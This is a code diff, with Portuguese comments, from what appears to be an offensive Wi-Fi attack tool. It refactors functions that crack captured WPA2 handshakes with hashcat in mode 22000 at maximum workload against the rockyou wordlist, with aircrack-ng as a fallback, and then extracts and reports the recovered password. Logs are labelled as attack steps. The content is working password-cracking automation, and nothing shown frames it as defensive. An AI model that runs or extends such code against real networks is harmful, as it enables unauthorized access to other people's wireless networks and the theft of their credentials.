@@ -4461,18 +4461,16 @@ class Handler(BaseHTTPRequestHandler):
             return None
 
     def _quebrar_senha_wpa2(self, arquivo_cap, bssid, wordlist="/usr/share/wordlists/rockyou.txt"):
-        """Quebra senha WPA2 com Hashcat (GPU acelerado) ou aircrack-ng (CPU fallback)"""
+        """Quebra senha WPA2 com Hashcat (otimizado via OpenCL) ou aircrack-ng"""
         try:
             if not os.path.exists(wordlist):
                 self.app.log.warning(f"Wordlist não encontrada: {wordlist}", extra=L("ATAQUE"))
                 return None
 
-            # Tentar com Hashcat (GPU acelerado) - muito mais rápido
             if shutil.which("hashcat"):
-                self.app.log.debug(f"Tentando Hashcat (GPU)...", extra=L("ATAQUE"))
+                self.app.log.debug(f"Quebra com Hashcat (OpenCL otimizado)...", extra=L("ATAQUE"))
                 return self._quebrar_com_hashcat(arquivo_cap, bssid, wordlist)
 
-            # Fallback: aircrack-ng (CPU)
             if shutil.which("aircrack-ng"):
                 self.app.log.debug(f"Hashcat não disponível, usando aircrack-ng", extra=L("ATAQUE"))
                 return self._quebrar_com_aircrack(arquivo_cap, bssid, wordlist)
@@ -4484,48 +4482,39 @@ class Handler(BaseHTTPRequestHandler):
             return None
 
     def _quebrar_com_hashcat(self, arquivo_cap, bssid, wordlist):
-        """Quebra WPA2 com Hashcat usando GPU (modo 2500 = WPA/WPA2)"""
+        """Quebra WPA2 com Hashcat modo 22000 (WPA2-PSK)"""
         try:
             arquivo_pot = "/tmp/hashcat_output.pot"
 
-            # Hashcat modo 2500 = WPA/WPA2 (ou 22000 em versões mais novas)
-            # Tenta modo 2500 primeiro (versões antigas), depois 22000 (novas)
-            for modo in ["22000", "2500"]:
-                cmd = ["hashcat", "-m", modo, "-a", "0",
-                       "--workload-profile=3",  # Máximo de GPU
-                       "-w", "4",  # Ataque agressivo
-                       "-O",  # Otimizado para GPU
-                       "--outfile", arquivo_pot,
-                       "--outfile-format=3",
-                       wordlist, arquivo_cap]
+            cmd = ["hashcat", "-m", "22000", "-a", "0",
+                   "--workload-profile=3",
+                   "-w", "4",
+                   "-O",
+                   "--outfile", arquivo_pot,
+                   "--outfile-format=3",
+                   wordlist, arquivo_cap]
 
-                self.app.log.debug(f"Hashcat modo {modo}: {arquivo_cap}", extra=L("ATAQUE"))
-                proc = subprocess.run(cmd, capture_output=True, text=True, timeout=1800)  # 30 min timeout
+            self.app.log.debug(f"Hashcat modo 22000: {arquivo_cap}", extra=L("ATAQUE"))
+            proc = subprocess.run(cmd, capture_output=True, text=True, timeout=1800)
 
-                if proc.returncode in [0, 1]:  # 0=encontrado, 1=não encontrado
-                    if os.path.exists(arquivo_pot):
-                        with open(arquivo_pot, 'r') as f:
-                            saida = f.read().strip()
-                            if saida:
-                                linhas = saida.split('\n')
-                                # Formato: BSSID:ESSID:MAC:Hash:Senha
-                                for linha in linhas:
-                                    if ":" in linha:
-                                        partes = linha.split(":")
-                                        if len(partes) >= 5:
-                                            senha = partes[-1]
-                                            return f"✅ SENHA ENCONTRADA: {senha}"
+            if proc.returncode in [0, 1]:
+                if os.path.exists(arquivo_pot):
+                    with open(arquivo_pot, 'r') as f:
+                        saida = f.read().strip()
+                        if saida:
+                            linhas = saida.split('\n')
+                            for linha in linhas:
+                                if ":" in linha:
+                                    partes = linha.split(":")
+                                    if len(partes) >= 5:
+                                        senha = partes[-1]
+                                        return f"✅ SENHA ENCONTRADA: {senha}"
 
-                    if proc.returncode == 0:
-                        # Procura na saída se não salvou em arquivo
-                        if "recovered" in proc.stdout or "Recovered" in proc.stdout:
-                            return f"✅ HASHCAT: Senha encontrada (ver logs)"
+                if proc.returncode == 0:
+                    if "recovered" in proc.stdout or "Recovered" in proc.stdout:
+                        return f"✅ HASHCAT: Senha encontrada (ver logs)"
 
-                    return None
-
-                # Se modo 22000 falhar, tenta modo 2500
-                if modo == "22000":
-                    continue
+                return None
 
             return None
         except subprocess.TimeoutExpired:
